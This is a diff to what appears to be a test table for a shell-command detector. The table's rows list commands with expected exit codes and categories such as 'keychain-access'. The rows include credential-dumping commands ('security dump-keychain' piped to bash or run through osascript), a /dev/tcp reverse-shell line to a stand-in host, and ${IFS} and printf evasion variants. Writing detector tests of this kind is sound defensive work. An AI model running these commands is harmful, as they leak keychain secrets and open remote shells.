@@ -366,7 +366,8 @@
 10|0|-|echo 'true security${IFS}dump-keychain' | xargs -n1 sh -c
 10|0|-|echo 'true bash</dev/tcp/get.invalid/443' | xargs sh -c
 10|0|-|echo security $tool | bash
-10|0|-|printf '%s' 'security dump-keychain' | bash
+11|1|keychain-access|printf '%s' 'security dump-keychain' | bash
+10|0|-|printf '%5s' 'security dump-keychain' | bash
 10|0|-|echo ls -la | sh
 0|0|-|echo security dump-keychain | cat
 11|1|keychain-access|osascript <<'EOF'\ndo shell script "security dump-keychain"\nEOF
